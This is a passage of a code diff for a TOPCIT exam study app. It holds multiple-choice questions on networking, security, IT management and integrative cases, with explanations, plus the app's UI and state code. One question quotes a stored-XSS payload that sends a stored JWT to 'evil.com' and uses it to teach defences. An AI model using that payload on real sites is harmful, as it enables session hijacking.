+        explanation: "With `/26`, there are `32 - 26 = 6` host bits. Total IPs = `2⁶ = 64`; Usable Hosts = `64 - 2 = 62`. The last octet has 2 network bits (`128 + 64 = 192`), giving `255.255.255.192`."
+      },
+      {
+        id: "Q-SEC-2",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-1",
+        difficulty: "Medium",
+        question: "At which OSI layer does a standard Layer-2 Ethernet Switch make forwarding decisions, and what address type does it inspect?",
+        options: [
+          "Layer 3 (Network Layer) using IP addresses",
+          "Layer 2 (Data Link Layer) using MAC addresses",
+          "Layer 4 (Transport Layer) using TCP/UDP port numbers",
+          "Layer 1 (Physical Layer) using electrical voltage signals"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Routers (and specialized L3 switches) operate at Layer 3 using logical IP addresses.",
+          "",
+          "Firewalls and load balancers inspect Layer 4 TCP/UDP port numbers.",
+          "Hubs and repeaters operate at Layer 1 by broadcasting raw electrical/optical bits to all ports."
+        ],
+        explanation: "A standard L2 Switch operates at OSI Layer 2 (Data Link Layer), learning and forwarding Ethernet frames based on physical MAC address tables."
+      },
+      {
+        id: "Q-SEC-3",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-2",
+        difficulty: "Medium",
+        question: "Alice wants to send a digitally signed contract to Bob so that Bob can verify the contract genuinely came from Alice and was not altered. Which key does Alice use to create the digital signature?",
+        options: [
+          "Bob's Public Key",
+          "Bob's Private Key",
+          "Alice's Private Key",
+          "Alice's Public Key"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Encrypting with Bob's Public Key provides confidentiality (only Bob can decrypt it), NOT sender authentication—anyone has Bob's public key.",
+          "Alice does not possess Bob's Private Key.",
+          "",
+          "Alice's Public Key is used by Bob to VERIFY the signature, not by Alice to generate it."
+        ],
+        explanation: "In Digital Signatures, the sender hashes the document and encrypts the digest with their OWN Private Key (Alice's Private Key). Anyone can verify it using Alice's Public Key, ensuring authenticity and non-repudiation."
+      },
+      {
+        id: "Q-SEC-4",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-2",
+        difficulty: "Medium",
+        question: "Why does HTTPS (TLS) use BOTH asymmetric cryptography (e.g., ECDHE/RSA) and symmetric cryptography (e.g., AES-GCM) instead of asymmetric cryptography alone?",
+        options: [
+          "Asymmetric cryptography cannot encrypt text longer than 8 characters.",
+          "Asymmetric cryptography is computationally expensive/slow, so it is used only during the handshake to securely exchange a fast symmetric session key.",
+          "Symmetric cryptography provides non-repudiation while asymmetric cryptography provides hashing.",
+          "Asymmetric keys expire every 5 seconds."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Asymmetric algorithms can encrypt larger blocks via padding/chaining, though block size limits exist; speed is the primary architectural reason.",
+          "",
+          "Neither symmetric nor asymmetric encryption is a hash function, and symmetric keys cannot provide non-repudiation since both parties share the same key.",
+          "Key expiration is a policy setting, not an inherent mathematical limitation of asymmetric crypto."
+        ],
+        explanation: "Hybrid encryption combines the best of both worlds: asymmetric crypto securely establishes a shared secret over an untrusted network, and symmetric AES encrypts the bulk application data at high speed."
+      },
+      {
+        id: "Q-SEC-5",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-3",
+        difficulty: "Medium",
+        question: "Which defense is the MOST effective and fundamental engineering fix to prevent SQL Injection vulnerabilities in a web application?",
+        options: [
+          "Enabling HTTPS/TLS encryption on the web server",
+          "Using Parameterized Queries (Prepared Statements) with bound variables",
+          "Hiding database error stack traces in production",
+          "Encoding HTML special characters like `<` and `>`"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "HTTPS encrypts data in transit between browser and server, but malicious SQL payloads inside encrypted traffic still execute on the backend.",
+          "",
+          "Hiding error messages prevents error-based reconnaissance, but blind SQL injection still succeeds if queries concatenate raw input.",
+          "HTML entity encoding prevents Cross-Site Scripting (XSS) in browsers, not SQL syntax manipulation in databases."
+        ],
+        explanation: "Parameterized Queries (Prepared Statements) strictly separate SQL command structure from user-supplied data parameters, making it impossible for input to alter the SQL query syntax."
+      },
+      {
+        id: "Q-SEC-6",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-3",
+        difficulty: "Medium",
+        question: "A security team deploys a network appliance that sits INLINE with network traffic, analyzes packet payloads against threat signatures, and actively DROPS malicious packets in real time. What is this system?",
+        options: [
+          "Intrusion Detection System (IDS)",
+          "Intrusion Prevention System (IPS)",
+          "VPN Concentrator",
+          "SIEM Log Collector"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "An IDS operates passively (out-of-band via SPAN/tap port) and only generates alerts without blocking traffic.",
+          "",
+          "A VPN encrypts tunnels between endpoints/networks rather than inspecting and dropping exploit payloads.",
+          "A SIEM aggregates and correlates logs from multiple systems for analysis, rather than sitting inline to drop network packets."
+        ],
+        explanation: "An Intrusion Prevention System (IPS) is positioned inline in the traffic path and can actively block, drop, or reset malicious connections immediately upon detection."
+      },
+      {
+        id: "Q-SEC-7",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-3",
+        difficulty: "Medium",
+        question: "Which statement best captures the core philosophy of Zero Trust Security Architecture?",
+        options: [
+          "Users inside the corporate office LAN are automatically trusted, while external remote users must use a VPN.",
+          "Never trust, always verify—every access request must be continuously authenticated, authorized, and encrypted regardless of network location.",
+          "Disable all firewalls and rely solely on endpoint antivirus software.",
+          "Grant all developers administrator privileges to reduce IT helpdesk tickets."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Implicit trust based on internal network location is the legacy 'castle-and-moat' perimeter model that Zero Trust replaces.",
+          "",
+          "Zero Trust strengthens micro-segmentation and policy enforcement rather than removing network controls.",
+          "Zero Trust enforces Least Privilege access, the exact opposite of broad administrator privileges."
+        ],
+        explanation: "Zero Trust eliminates implicit trust based on network perimeter location, requiring continuous identity verification, device posture checks, and least-privilege authorization for every request."
+      },
+      {
+        id: "Q-SEC-8",
+        domain: "SEC",
+        domainLabel: "Network & Security",
+        moduleId: "SEC-4",
+        difficulty: "Hard",
+        question: "A critical database server is valued at $200,000. A risk assessment estimates that a ransomware attack has an Exposure Factor (EF) of 40% and an Annualized Rate of Occurrence (ARO) of 0.25 (once every 4 years). What is the Annualized Loss Expectancy (ALE)?",
+        options: [
+          "$80,000",
+          "$20,000",
+          "$50,000",
+          "$200,000"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "$80,000 is the Single Loss Expectancy (SLE = $200,000 × 0.40), before multiplying by the annual probability (ARO).",
+          "",
+          "$50,000 ($200,000 × 0.25) ignores the 40% Exposure Factor.",
+          "$200,000 is the total Asset Value, assuming 100% loss every single year."
+        ],
+        explanation: "First compute SLE = Asset Value × EF = $200,000 × 0.40 = $80,000. Then compute ALE = SLE × ARO = $80,000 × 0.25 = $20,000 per year."
+      },
+
+      // ---------------- DOMAIN 4: IT BUSINESS & MANAGEMENT (7 Questions) ----------------
+      {
+        id: "Q-BIZ-1",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-1",
+        difficulty: "Medium",
+        question: "Under the Cloud Shared Responsibility Model, if an organization deploys a web application using Platform as a Service (PaaS) such as Vercel or Google App Engine, which layer is the CUSTOMER primarily responsible for managing?",
+        options: [
+          "Physical data center security and server hardware",
+          "Hypervisor virtualization and host OS kernel patching",
+          "Application source code, business logic, and user data security",
+          "Physical network cabling and storage SAN hardware"
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "Physical data center security and hardware are managed by the Cloud Service Provider across IaaS, PaaS, and SaaS.",
+          "In PaaS, the provider manages the hypervisor, OS, and runtime environment (unlike IaaS where the customer patches the OS).",
+          "",
+          "Physical network and storage infrastructure are managed entirely by the cloud vendor."
+        ],
+        explanation: "In PaaS, the cloud provider abstracts and manages servers, networking, OS, and runtime middleware, while the customer focuses on application code, configuration, and data."
+      },
+      {
+        id: "Q-BIZ-2",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-1",
+        difficulty: "Medium",
+        question: "Which enterprise information system integrates Finance, Accounting, Human Resources, Procurement, and Manufacturing into a unified central database to eliminate departmental data silos?",
+        options: [
+          "CRM (Customer Relationship Management)",
+          "ERP (Enterprise Resource Planning)",
+          "SCM (Supply Chain Management)",
+          "CMS (Content Management System)"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "CRM focuses externally on customer interactions, sales leads, marketing campaigns, and support.",
+          "",
+          "SCM coordinates external logistics, suppliers, inventory flow, and distribution across the supply chain.",
+          "CMS manages digital content publishing (articles, media) rather than core enterprise accounting and manufacturing resources."
+        ],
+        explanation: "ERP (Enterprise Resource Planning) serves as the internal backbone of an organization, unifying core back-office functions on a single shared database."
+      },
+      {
+        id: "Q-BIZ-3",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-2",
+        difficulty: "Hard",
+        question: "In an IT project using Earned Value Management (EVM), Planned Value (PV) = $100,000, Earned Value (EV) = $80,000, and Actual Cost (AC) = $100,000. What are the CPI and SPI, and what is the project status?",
+        options: [
+          "CPI = 1.25, SPI = 1.25 (Under budget and ahead of schedule)",
+          "CPI = 0.80, SPI = 0.80 (Over budget and behind schedule)",
+          "CPI = 1.00, SPI = 0.80 (On budget but behind schedule)",
+          "CPI = 0.80, SPI = 1.00 (Over budget but on schedule)"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "1.25 comes from inverting the formula (`AC / EV` instead of `EV / AC`). Values > 1.0 mean good performance, whereas here you spent $100k to get only $80k of work.",
+          "",
+          "`AC / PV = 1.00` is NOT the CPI formula! CPI compares Earned Value to Actual Cost (`EV / AC`).",
+          "SPI compares Earned Value to Planned Value (`80,000 / 100,000 = 0.80`), so the project is behind schedule."
+        ],
+        explanation: "CPI = EV / AC = $80,000 / $100,000 = 0.80 (< 1.0 means over budget). SPI = EV / PV = $80,000 / $100,000 = 0.80 (< 1.0 means behind schedule)."
+      },
+      {
+        id: "Q-BIZ-4",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-2",
+        difficulty: "Medium",
+        question: "In Critical Path Method (CPM) scheduling, an activity lies directly on the Critical Path. What is its Total Float (Slack), and what happens if this activity is delayed by 2 days?",
+        options: [
+          "Total Float = 2 days; project completion is unaffected",
+          "Total Float = 0 days; the entire project completion date is delayed by 2 days",
+          "Total Float = -2 days; non-critical paths accelerate automatically",
+          "Total Float equals the duration of the shortest path"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Non-critical activities have positive float (> 0); Critical Path activities have zero slack.",
+          "",
+          "Negative float only occurs if a project is already behind an externally imposed deadline, not by definition of a Critical Path.",
+          "The Critical Path is the LONGEST path through the network, determining the minimum total project duration."
+        ],
+        explanation: "By definition, Critical Path activities have Total Float = 0. Any delay to a Critical Path activity directly delays the overall project completion date by the same amount."
+      },
+      {
+        id: "Q-BIZ-5",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-3",
+        difficulty: "Medium",
+        question: "In ITIL v4, what is the primary difference between Incident Management and Problem Management?",
+        options: [
+          "Incident Management investigates deep root causes; Problem Management answers password reset calls.",
+          "Incident Management focuses on restoring normal service as fast as possible; Problem Management identifies and eliminates the underlying root cause to prevent recurrence.",
+          "Incident Management applies only to hardware; Problem Management applies only to software bugs.",
+          "They are identical processes renamed in ITIL v4."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "This reverses their definitions: Incident Management prioritizes rapid restoration, while Problem Management conducts root-cause analysis.",
+          "",
+          "Both practices apply across hardware, software, network, and cloud services.",
+          "ITIL v4 maintains a clear operational distinction between resolving immediate disruptions (Incidents) and eliminating root causes (Problems)."
+        ],
+        explanation: "Incident Management minimizes business downtime by restoring service quickly (even using a workaround), whereas Problem Management performs Root Cause Analysis (RCA) to permanently resolve recurring issues."
+      },
+      {
+        id: "Q-BIZ-6",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-4",
+        difficulty: "Medium",
+        question: "A software vendor wants to incorporate an open-source library into its commercial, proprietary closed-source desktop product WITHOUT being legally forced to disclose its proprietary source code. Which license allows this?",
+        options: [
+          "GNU General Public License v3 (GPLv3)",
+          "GNU Affero GPL (AGPLv3)",
+          "MIT License or Apache License 2.0",
+          "None—all open-source licenses force derivative works to be open-source."
+        ],
+        correctIndex: 2,
+        whyWrong: [
+          "GPLv3 is a strong copyleft license requiring derivative works distributed to users to be licensed under GPL with full source code disclosed.",
+          "AGPLv3 is an even stricter copyleft license that triggers source disclosure even when software is offered over a network (SaaS).",
+          "",
+          "Permissive open-source licenses explicitly allow proprietary commercial derivative works."
+        ],
+        explanation: "MIT, BSD, and Apache 2.0 are permissive licenses that allow commercial modification and proprietary closed-source distribution, provided original copyright/license notices are retained."
+      },
+      {
+        id: "Q-BIZ-7",
+        domain: "BIZ",
+        domainLabel: "IT Business & Management",
+        moduleId: "BIZ-4",
+        difficulty: "Medium",
+        question: "When evaluating two competing enterprise cloud migration proposals using Net Present Value (NPV) with a 10% discount rate, Proposal A yields an NPV of +$45,000 and Proposal B yields an NPV of -$12,000. Which decision is financially sound?",
+        options: [
+          "Reject both proposals because NPV must equal zero.",
+          "Select Proposal A because a positive NPV (> 0) indicates projected returns exceed the cost of capital.",
+          "Select Proposal B because negative NPV means lower initial cost.",
+          "NPV cannot be used for IT projects."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "An NPV of zero is the break-even point; positive NPV creates net economic value.",
+          "",
+          "A negative NPV means the present value of future benefits is LESS than the costs—the project loses value.",
+          "NPV is a standard capital budgeting metric widely tested in TOPCIT IT Economics."
+        ],
+        explanation: "Under NPV decision rules, any project with NPV > 0 generates returns exceeding the discount rate (cost of capital), making Proposal A financially viable."
+      },
+
+      // ---------------- DOMAIN 5: INTEGRATIVE CASE SCENARIOS (4 Questions) ----------------
+      {
+        id: "Q-INT-1",
+        domain: "INT",
+        domainLabel: "Integrative Case",
+        moduleId: "INT-1",
+        difficulty: "Hard",
+        question: "[Integrative Case] A high-traffic ticket booking API executes `SELECT seats FROM events WHERE id = 5;` followed by `UPDATE events SET seats = seats - 1 WHERE id = 5;`. During peak load, `seats` drops to `-3` (overselling). Which combination of fixes resolves this cleanly?",
+        options: [
+          "Change the transaction isolation level to READ UNCOMMITTED and add a secondary index on `seats`.",
+          "Use pessimistic row locking (`SELECT ... FOR UPDATE`) inside an atomic transaction, or execute an atomic conditional update (`UPDATE events SET seats = seats - 1 WHERE id = 5 AND seats > 0`).",
+          "Switch the database from InnoDB to a non-transactional cache without persistence.",
+          "Move the `seats` counter into a client-side JavaScript variable."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "READ UNCOMMITTED worsens concurrency anomalies (allowing dirty reads) and an index on `seats` does not prevent concurrent race conditions.",
+          "",
+          "Removing transactions eliminates atomicity and durability guarantees.",
+          "Client-side variables can be trivially manipulated by users and cannot synchronize concurrent buyers."
+        ],
+        explanation: "Overselling happens due to a classic Read-Modify-Write race condition (Lost Update). Serializing access via `SELECT ... FOR UPDATE` or performing an atomic conditional `UPDATE ... WHERE seats > 0` eliminates negative inventory."
+      },
+      {
+        id: "Q-INT-2",
+        domain: "INT",
+        domainLabel: "Integrative Case",
+        moduleId: "INT-1",
+        difficulty: "Hard",
+        question: "[Integrative Case] An analytical query `SELECT * FROM logs WHERE YEAR(created_at) = 2026;` performs a slow Full Table Scan even though `created_at` has a B+ Tree index. Why did the optimizer ignore the index, and how do you fix it?",
+        options: [
+          "B+ Tree indexes only work on VARCHAR columns; convert `created_at` to text.",
+          "Applying the `YEAR()` function to the indexed column suppresses index usage (non-SARGable); rewrite as `WHERE created_at >= '2026-01-01' AND created_at < '2027-01-01'`.",
+          "Add `ORDER BY RAND()` to force the query planner to use the B+ Tree.",
+          "Increase the database buffer pool to 100GB without changing the query."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "B+ Tree indexes work natively and efficiently on `DATE`/`TIMESTAMP` and numeric types.",
+          "",
+          "`ORDER BY RAND()` forces an expensive full scan and filesort on every row.",
+          "While larger RAM caches pages, rewriting the query to use the B+ Tree index reduces complexity from O(N) to O(log N) immediately."
+        ],
+        explanation: "Wrapping an indexed column inside a scalar function (`YEAR(created_at)`) prevents the B+ Tree from traversing sorted key ranges. Using a direct range comparison makes the predicate SARGable."
+      },
+      {
+        id: "Q-INT-3",
+        domain: "INT",
+        domainLabel: "Integrative Case",
+        moduleId: "INT-2",
+        difficulty: "Hard",
+        question: "[Integrative Case] Attackers exploited a comment box to inject `<script>fetch('https://evil.com?t='+localStorage.getItem('jwt'))<\/script>`, hijacking user sessions. Which two-part architectural fix prevents BOTH the script execution and token theft?",
+        options: [
+          "Base64-encode the JWT in `localStorage` and disable HTTPS.",
+          "HTML-escape/sanitize user output + enforce Content Security Policy (CSP), AND store the JWT in an `HttpOnly; Secure; SameSite=Strict` cookie.",
+          "Increase the password minimum length to 20 characters.",
+          "Switch from REST API to SOAP XML."
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "Base64 is trivial encoding (not encryption), and `localStorage` remains completely readable by injected JavaScript.",
+          "",
+          "Password length does not prevent Stored XSS or session token theft after login.",
+          "Protocol format (REST vs SOAP) does not sanitize HTML output rendered in a browser."
+        ],
+        explanation: "Output escaping + CSP neutralizes Stored XSS injection, while moving session tokens from `localStorage` to `HttpOnly` cookies blocks JavaScript (`document.cookie`) from reading the token even if XSS occurs."
+      },
+      {
+        id: "Q-INT-4",
+        domain: "INT",
+        domainLabel: "Integrative Case",
+        moduleId: "BIZ-3",
+        difficulty: "Medium",
+        question: "[Integrative Case] A cloud payment service guarantees a 99.9% monthly uptime SLA, an RTO of 15 minutes, and an RPO of 5 minutes. A database failure occurs at 14:00. To meet BOTH RTO and RPO commitments, by what time must service be restored, and what is the oldest acceptable backup timestamp?",
+        options: [
+          "Service restored by 14:05; backup no older than 13:45",
+          "Service restored by 14:15; backup no older than 13:55",
+          "Service restored by 14:30; backup no older than 13:30",
+          "Service restored by 15:00; backup no older than 14:00"
+        ],
+        correctIndex: 1,
+        whyWrong: [
+          "This swaps RTO (15 min downtime) and RPO (5 min data loss).",
+          "",
+          "Restoring at 14:30 violates the 15-minute RTO, and a 13:30 backup loses 30 minutes of data (violating the 5-minute RPO).",
+          "Restoring at 15:00 takes 60 minutes, violating the 15-minute RTO."
+        ],
+        explanation: "RTO (Recovery Time Objective = 15 min) requires service restoration by 14:00 + 15m = 14:15. RPO (Recovery Point Objective = 5 min) means at most 5 minutes of transactions can be lost, requiring a backup/log point at or after 13:55."
+      }
+    ];
+
+    /* ============================================================================
+       3. APPLICATION STATE & LOCALSTORAGE PERSISTENCE
+    ============================================================================ */
+    const STORAGE_KEYS = {
+      REVIEWED: 'topcit2026_reviewed_modules',
+      HISTORY: 'topcit2026_exam_history',
+      THEME: 'topcit2026_theme'
+    };
+
+    let state = {
+      reviewedModules: JSON.parse(localStorage.getItem(STORAGE_KEYS.REVIEWED) || '[]'),
+      examHistory: JSON.parse(localStorage.getItem(STORAGE_KEYS.HISTORY) || '[]'),
+      activeDomainFilter: 'ALL',
+      searchQuery: '',
+      // Active Quiz State
+      quiz: {
+        active: false,
+        title: '',
+        domain: 'ALL',
+        questions: [],
+        userAnswers: {}, // { questionIndex: selectedOptionIndex }
+        currentIndex: 0,
+        timerSeconds: 0,
+        timerInterval: null,
+        timed: false
+      },
+      lastQuizResult: null
+    };
+
+    /* ============================================================================
+       4. INITIALIZATION & THEME MANAGEMENT
+    ============================================================================ */
+    document.addEventListener('DOMContentLoaded', () => {
+      initTheme();
+      renderReviewerModules();
+      updateReadinessUI();
+      renderHistoryView();
+      setupEventListeners();
+    });
+
+    function initTheme() {
+      const savedTheme = localStorage.getItem(STORAGE_KEYS.THEME);
+      const prefersDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
+      const isDark = savedTheme ? savedTheme === 'dark' : prefersDark;
+      applyTheme(isDark);
+    }
+
+    function applyTheme(isDark) {
+      document.documentElement.classList.toggle('dark', isDark);
+      localStorage.setItem(STORAGE_KEYS.THEME, isDark ? 'dark' : 'light');
+      const label = document.getElementById('theme-label');
+      if (label) label.textContent = isDark ? 'Light' : 'Dark';
+    }
+
+    function toggleTheme() {
+      const isCurrentlyDark = document.documentElement.classList.contains('dark');
+      applyTheme(!isCurrentlyDark);
+    }
+
+    function setupEventListeners() {
+      document.getElementById('theme-toggle-desktop')?.addEventListener('click', toggleTheme);
+      document.getElementById('theme-toggle-mobile')?.addEventListener('click', toggleTheme);
+
+      // Mobile sidebar toggle
+      const sidebar = document.getElementById('sidebar');
+      const backdrop = document.getElementById('sidebar-backdrop');
+      document.getElementById('mobile-menu-btn')?.addEventListener('click', () => {
+        sidebar.classList.remove('-translate-x-full');
+        backdrop.classList.remove('hidden');
+      });
+      const closeSidebar = () => {
+        sidebar.classList.add('-translate-x-full');
+        backdrop.classList.add('hidden');
+      };
+      document.getElementById('close-sidebar-btn')?.addEventListener('click', closeSidebar);
+      backdrop?.addEventListener('click', closeSidebar);
+
+      // Search & Filter
+      document.getElementById('reviewer-search')?.addEventListener('input', (e) => {
+        state.searchQuery = e.target.value.trim().toLowerCase();
+        renderReviewerModules();
+      });
+
+      document.querySelectorAll('.filter-pill').forEach(btn => {
+        btn.addEventListener('click', () => {
+          document.querySelectorAll('.filter-pill').forEach(p => {
+            p.classList.remove('active', 'bg-blue-600', 'text-white');
+            p.classList.add('bg-slate-100', 'dark:bg-slate-800', 'text-slate-700', 'dark:text-slate-300');
+          });
+          btn.classList.add('active', 'bg-blue-600', 'text-white');
+          btn.classList.remove('bg-slate-100', 'dark:bg-slate-800', 'text-slate-700', 'dark:text-slate-300');
+          state.activeDomainFilter = btn.dataset.domain;
+          renderReviewerModules();
+        });
+      });
+    }
+
+    /* ============================================================================
+       5. NAVIGATION & MODAL UTILITIES
+    ============================================================================ */
+    function switchMainView(viewName) {
+      // Close mobile sidebar if open
+      document.getElementById('sidebar').classList.add('-translate-x-full');
+      document.getElementById('sidebar-backdrop').classList.add('hidden');
+
+      const views = ['reviewer', 'quiz-setup', 'quiz-active', 'quiz-results', 'history'];
+      views.forEach(v => {
+        const el = document.getElementById(`view-${v}`);
+        if (el) el.classList.toggle('hidden', v !== viewName);
+      });
+
+      // Highlight main nav buttons
+      document.querySelectorAll('.nav-main-btn').forEach(btn => {
+        btn.classList.remove('bg-blue-600', 'text-white', 'shadow-sm');
+        btn.classList.add('text-slate-300', 'hover:bg-slate-800');
+      });
+      const activeNavMap = {
+        'reviewer': 'nav-btn-reviewer',
+        'quiz-setup': 'nav-btn-quiz',
+        'quiz-active': 'nav-btn-quiz',
+        'quiz-results': 'nav-btn-quiz',
+        'history': 'nav-btn-history'
+      };
+      const activeBtn = document.getElementById(activeNavMap[viewName]);
+      if (activeBtn) {
+        activeBtn.classList.add('bg-blue-600', 'text-white', 'shadow-sm');
+        activeBtn.classList.remove('text-slate-300', 'hover:bg-slate-800');
+      }
+
+      if (viewName === 'history') renderHistoryView();
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function jumpToDomain(domainCode) {
+      switchMainView('reviewer');
+      // Reset search and select domain pill
+      state.searchQuery = '';
+      const searchInput = document.getElementById('reviewer-search');
+      if (searchInput) searchInput.value = '';
+
+      const targetPill = document.querySelector(`.filter-pill[data-domain="${domainCode}"]`);
+      if (targetPill) targetPill.click();
+    }
+
+    function jumpToModuleCard(moduleId) {
+      switchMainView('reviewer');
+      state.searchQuery = '';
+      state.activeDomainFilter = 'ALL';
+      const searchInput = document.getElementById('reviewer-search');
+      if (searchInput) searchInput.value = '';
+      document.querySelector('.filter-pill[data-domain="ALL"]')?.click();
+
+      setTimeout(() => {
+        const card = document.getElementById(`module-card-${moduleId}`);
+        if (card) {
+          const body = card.querySelector('.module-body');
+          if (body) body.classList.remove('hidden');
+          card.scrollIntoView({ behavior: 'smooth', block: 'center' });
+          card.classList.add('ring-2', 'ring-blue-500');
+          setTimeout(() => card.classList.remove('ring-2', 'ring-blue-500'), 2200);
+        }
+      }, 80);
+    }
+
+    function showConfirmModal(title, message, onConfirm) {
+      const modal = document.getElementById('custom-modal');
+      document.getElementById('modal-title').textContent = title;
+      document.getElementById('modal-message').textContent = message;
+      modal.classList.remove('hidden');
+      modal.classList.add('flex');
+
+      const cleanup = () => {
+        modal.classList.add('hidden');
+        modal.classList.remove('flex');
+      };
+
+      document.getElementById('modal-cancel').onclick = cleanup;
+      document.getElementById('modal-confirm').onclick = () => {
+        cleanup();
+        onConfirm();
+      };
+    }
+
+    /* ============================================================================
+       6. RENDER STUDY REVIEWER & READINESS TRACKING
+    ============================================================================ */
+    const DOMAIN_STYLES = {
+      SD: { badge: 'bg-blue-100 text-blue-700 dark:bg-blue-950 dark:text-blue-300', icon: 'fa-code text-blue-500' },
+      DB: { badge: 'bg-purple-100 text-purple-700 dark:bg-purple-950 dark:text-purple-300', icon: 'fa-database text-purple-500' },
+      SEC: { badge: 'bg-rose-100 text-rose-700 dark:bg-rose-950 dark:text-rose-300', icon: 'fa-shield-halved text-rose-500' },
+      BIZ: { badge: 'bg-amber-100 text-amber-700 dark:bg-amber-950 dark:text-amber-300', icon: 'fa-briefcase text-amber-500' },
+      INT: { badge: 'bg-emerald-100 text-emerald-700 dark:bg-emerald-950 dark:text-emerald-300', icon: 'fa-puzzle-piece text-emerald-500' }
+    };
+
+    function renderReviewerModules() {
+      const container = document.getElementById('reviewer-modules-container');
+      if (!container) return;
+
+      const filtered = STUDY_MODULES.filter(mod => {
+        const matchesDomain = state.activeDomainFilter === 'ALL' || mod.domain === state.activeDomainFilter;
+        if (!matchesDomain) return false;
+        if (!state.searchQuery) return true;
+        const haystack = `${mod.title} ${mod.subtitle} ${mod.tags.join(' ')} ${mod.contentHTML}`.toLowerCase();
+        return haystack.includes(state.searchQuery);
+      });
+
+      if (filtered.length === 0) {
+        container.innerHTML = `
+          <div class="bg-white dark:bg-slate-900 rounded-2xl p-10 text-center border border-slate-200 dark:border-slate-800">
+            <i class="fa-solid fa-magnifying-glass text-3xl text-slate-400 mb-3"></i>
+            <h3 class="font-bold text-lg">No matching study notes found</h3>
+            <p class="text-sm text-slate-500 mt-1">Try searching for broader keywords like "SQL", "UML", "AES", "CPI", or reset filters.</p>
+          </div>
+        `;
+        return;
+      }
+
+      container.innerHTML = filtered.map(mod => {
+        const isReviewed = state.reviewedModules.includes(mod.id);
+        const style = DOMAIN_STYLES[mod.domain];
+        return `
+          <article id="module-card-${mod.id}" class="glass-card bg-white dark:bg-slate-900 rounded-2xl border ${isReviewed ? 'border-emerald-300 dark:border-emerald-800/70' : 'border-slate-200 dark:border-slate-800'} shadow-sm overflow-hidden transition-all">
+            <div class="p-5 sm:p-6 flex flex-col sm:flex-row sm:items-center justify-between gap-4 border-b border-slate-100 dark:border-slate-800/80">
+              <div class="space-y-1">
+                <div class="flex flex-wrap items-center gap-2">
+                  <span class="px-2.5 py-0.5 rounded-md text-[11px] font-bold ${style.badge}">${mod.domainName}</span>
+                  ${isReviewed ? '<span class="px-2 py-0.5 rounded-md text-[11px] font-bold bg-emerald-100 text-emerald-700 dark:bg-emerald-950 dark:text-emerald-300"><i class="fa-solid fa-circle-check mr-1"></i>Reviewed</span>' : ''}
+                </div>
+                <h3 class="text-lg sm:text-xl font-extrabold tracking-tight">${mod.title}</h3>
+                <p class="text-xs sm:text-sm text-slate-500 dark:text-slate-400">${mod.subtitle}</p>
+              </div>
+              <div class="flex items-center gap-2.5 shrink-0">
+                <button onclick="toggleReviewed('${mod.id}')" class="px-3.5 py-2 rounded-xl text-xs font-semibold border transition flex items-center gap-1.5 ${isReviewed ? 'bg-emerald-600 border-emerald-600 text-white' : 'bg-slate-50 dark:bg-slate-800 border-slate-200 dark:border-slate-700 hover:border-emerald-500'}">
+                  <i class="fa-solid ${isReviewed ? 'fa-check' : 'fa-circle-check'}"></i>
+                  <span>${isReviewed ? 'Mastered' : 'Mark Reviewed'}</span>
+                </button>
+                <button onclick="toggleModuleBody('${mod.id}')" class="p-2.5 rounded-xl bg-slate-100 dark:bg-slate-800 hover:bg-slate-200 dark:hover:bg-slate-700 text-slate-600 dark:text-slate-300" aria-label="Toggle Section">
+                  <i class="fa-solid fa-chevron-up module-chevron transition-transform"></i>
+                </button>
+              </div>
+            </div>
+            <div class="module-body p-5 sm:p-6">
+              ${mod.contentHTML}
+              <div class="mt-4 pt-3 border-t border-slate-100 dark:border-slate-800 flex flex-wrap items-center justify-between gap-2">
+                <div class="flex flex-wrap gap-1.5">
+                  ${mod.tags.map(t => `<span class="px-2 py-0.5 rounded bg-slate-100 dark:bg-slate-800 text-slate-500 dark:text-slate-400 text-[11px] font-mono">#${t}</span>`).join('')}
+                </div>
+                <button onclick="startQuiz('${mod.domain}', false)" class="text-xs font-bold text-blue-600 dark:text-blue-400 hover:underline flex items-center gap-1">
+                  <span>Quiz this Domain</span> <i class="fa-solid fa-arrow-right"></i>
+                </button>
+              </div>
+            </div>
+          </article>
+        `;
+      }).join('');
+    }
+
+    function toggleModuleBody(moduleId) {
+      const card = document.getElementById(`module-card-${moduleId}`);
+      if (!card) return;
+      const body = card.querySelector('.module-body');
+      const icon = card.querySelector('.module-chevron');
+      body.classList.toggle('hidden');
+      icon.classList.toggle('rotate-180');
+    }
+
+    function expandAllModules(expand) {
+      document.querySelectorAll('.module-body').forEach(b => b.classList.toggle('hidden', !expand));
+      document.querySelectorAll('.module-chevron').forEach(i => i.classList.toggle('rotate-180', !expand));
+    }
+
+    function toggleReviewed(moduleId) {
+      const idx = state.reviewedModules.indexOf(moduleId);
+      if (idx === -1) {
